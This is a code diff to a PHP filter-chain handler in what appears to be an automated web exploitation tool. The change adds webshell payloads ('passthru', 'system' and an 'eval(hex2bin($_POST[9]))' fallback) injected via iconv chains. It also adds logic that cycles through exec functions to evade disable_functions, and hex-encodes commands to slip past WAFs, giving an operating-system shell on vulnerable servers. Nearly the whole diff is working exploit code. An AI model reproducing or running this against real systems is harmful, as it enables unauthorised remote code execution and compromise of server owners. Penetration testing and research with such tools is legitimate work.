@@ -529,21 +529,43 @@ class PhpFilterHandler(BaseRceHandler):
     content (not just reads it), we can prepend PHP code via iconv
     chain and pass commands through a POST parameter.
 
-    The PHP code template is::
+    Two modes are tried in order:
 
-        <?php eval($_POST[9]);//?>
+    1. **Direct exec** — the iconv chain itself calls
+       ``passthru(hex2bin($_POST[9]))`` (or ``system``).  POST data
+       is the hex-encoded shell command; output markers are added as
+       shell ``echo`` commands.  No ``eval()`` needed.
 
-    ``eval()`` is a language construct — it CANNOT be disabled via
-    ``disable_functions``.  ``?>`` closes the PHP tag so all garbled
-    iconv content after it becomes HTML output (no parse errors).
-    Commands are passed via POST parameter ``9`` as PHP code.
-    The iconv chain is built once and reused for every command.
+    2. **eval fallback** — the iconv chain calls
+       ``eval(hex2bin($_POST[9]))``.  POST data is the hex-encoded
+       PHP code (which may contain any characters).  Used when all
+       direct exec functions are in ``disable_functions``.
+
+    Both modes send purely alphanumeric POST data, avoiding
+    quote-escaping issues (magic_quotes, WAF, etc.).
     """
+
+    DIRECT_EXEC_CANDIDATES = [
+        ('passthru', '<?php passthru(hex2bin($_POST[9]));  //?>'),
+        ('system', '<?php system(hex2bin($_POST[9])); //?>'),
+    ]
+
+    EVAL_PHP_CODE = '<?php eval(hex2bin($_POST[9]));//?>'
+
+    EVAL_EXEC_FUNCS = [
+        ('passthru', 'passthru(hex2bin("{hex_cmd}"))'),
+        ('system', 'system(hex2bin("{hex_cmd}"))'),
+        ('shell_exec', 'echo shell_exec(hex2bin("{hex_cmd}"))'),
+        ('exec', 'exec(hex2bin("{hex_cmd}"),$o);echo implode("\\n",$o)'),
+    ]
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         self._filter_chain = None
         self._is_executable = None
+        self._exec_mode = None   # 'direct' or 'eval'
+        self._exec_func = None   # e.g. 'passthru', 'system'
+        self._eval_tpl = None    # template for eval mode
         self._wrapper_target = self.finding.extra.get(
             'wrapper_target', self.config.php_wrapper_target)
 
@@ -558,28 +580,31 @@ class PhpFilterHandler(BaseRceHandler):
             "php://filter is executable — building iconv chain "
             "for os-shell", bold=True)
 
-        self._build_chain()
-        if self._filter_chain is None:
-            return False
+        if self._try_direct_exec():
+            return True
 
-        # Test RCE
-        test_marker = random_string()
-        output = self.execute(f'echo {test_marker}')
-        if output is None:
-            return False
-        return test_marker in output
+        if self._try_eval_exec():
+            return True
+
+        self.logger.warning(
+            'all exec functions appear disabled')
+        return False
 
     def execute(self, cmd):
         if not self._filter_chain:
             return None
 
-        from urllib.parse import quote
-
-        hex_cmd = cmd.encode().hex()
-        php_code = (f'echo"{self.prefix_marker}";'
-                    f'passthru(hex2bin("{hex_cmd}"));'
-                    f'echo"{self.suffix_marker}";')
-        post_param = f'9={quote(php_code)}'
+        if self._exec_mode == 'direct':
+            wrapped = (f'echo {self.prefix_marker};{cmd};'
+                       f'echo {self.suffix_marker}')
+            post_param = f'9={wrapped.encode().hex()}'
+        else:
+            hex_cmd = cmd.encode().hex()
+            expr = self._eval_tpl.format(hex_cmd=hex_cmd)
+            php_code = (f'echo"{self.prefix_marker}";'
+                        f'{expr};'
+                        f'echo"{self.suffix_marker}";')
+            post_param = f'9={php_code.encode().hex()}'
 
         payload = self._filter_chain + self._wrapper_target
         full_payload = (self.config.prefix + payload
@@ -636,30 +661,88 @@ class PhpFilterHandler(BaseRceHandler):
 
         return False
 
-    def _build_chain(self):
-        """Build the reusable iconv chain for ``<?php eval($_POST[9]);//?>``.
-
-        26 bytes → base64 has trailing ``=`` which is stripped by
-        ``build_iconv_chain`` (PHP's base64_decode tolerates missing
-        padding).  Only ``+`` and ``/`` in the base64 body are fatal
-        (no iconv data files for 0x2B / 0x2F).
-        """
+    def _try_direct_exec(self):
+        """Try direct exec functions (no eval) in priority order."""
         from lib.php_wrapper import build_iconv_chain
 
-        php_code = '<?php eval($_POST[9]);//?>'
+        for func_name, php_code in self.DIRECT_EXEC_CANDIDATES:
+            b64 = base64.b64encode(
+                php_code.encode()).decode().rstrip('=')
+            if '+' in b64 or '/' in b64:
+                self.logger.debug(
+                    f'{func_name}: base64 has unsafe chars')
+                continue
 
-        b64 = base64.b64encode(php_code.encode()).decode().rstrip('=')
+            try:
+                chain = build_iconv_chain(php_code)
+            except Exception as e:
+                self.logger.debug(
+                    f'{func_name}: iconv chain build failed: {e}')
+                continue
+
+            self._filter_chain = chain
+            self._exec_mode = 'direct'
+            self._exec_func = func_name
+
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.info(
+                    f'using {func_name}() via direct iconv chain '
+                    f'(no eval)', bold=True)
+                return True
+
+            self.logger.debug(
+                f'{func_name}: test failed (likely disabled)')
+
+        self._filter_chain = None
+        self._exec_mode = None
+        self._exec_func = None
+        return False
+
+    def _try_eval_exec(self):
+        """Fall back to eval(hex2bin()) with each exec function."""
+        from lib.php_wrapper import build_iconv_chain
+
+        php_code = self.EVAL_PHP_CODE
+        b64 = base64.b64encode(
+            php_code.encode()).decode().rstrip('=')
         if '+' in b64 or '/' in b64:
             self.logger.debug(
-                f"php code base64 contains unsafe chars: {b64}")
-            self._filter_chain = None
-            return
+                'eval payload base64 has unsafe chars')
+            return False
 
         try:
-            self._filter_chain = build_iconv_chain(php_code)
+            chain = build_iconv_chain(php_code)
         except Exception as e:
-            self.logger.debug(f"iconv chain build failed: {e}")
-            self._filter_chain = None
+            self.logger.debug(
+                f'eval iconv chain build failed: {e}')
+            return False
+
+        self._filter_chain = chain
+        self._exec_mode = 'eval'
+
+        for func_name, tpl in self.EVAL_EXEC_FUNCS:
+            self._exec_func = func_name
+            self._eval_tpl = tpl
+
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.info(
+                    f'using {func_name}() via eval(hex2bin()) '
+                    f'fallback', bold=True)
+                return True
+
+            self.logger.debug(
+                f'{func_name}: eval test failed '
+                f'(likely disabled)')
+
+        self._filter_chain = None
+        self._exec_mode = None
+        self._exec_func = None
+        self._eval_tpl = None
+        return False
 
 
 # ======================================================================
